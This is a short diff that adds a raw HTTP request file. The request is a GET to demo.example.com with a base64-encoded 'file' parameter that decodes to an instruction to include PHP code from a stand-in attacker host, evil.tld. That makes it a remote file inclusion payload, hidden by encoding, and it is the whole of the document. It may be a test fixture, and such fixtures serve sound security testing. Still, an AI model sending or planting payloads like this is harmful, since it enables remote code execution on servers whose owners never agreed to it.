@@ -1,0 +1,4 @@
+GET /a?file=aW5jbHVkZT1odHRwczovL2V2aWwudGxkL3gucGhw HTTP/1.1
+Host: demo.example.com
+Connection: close
+
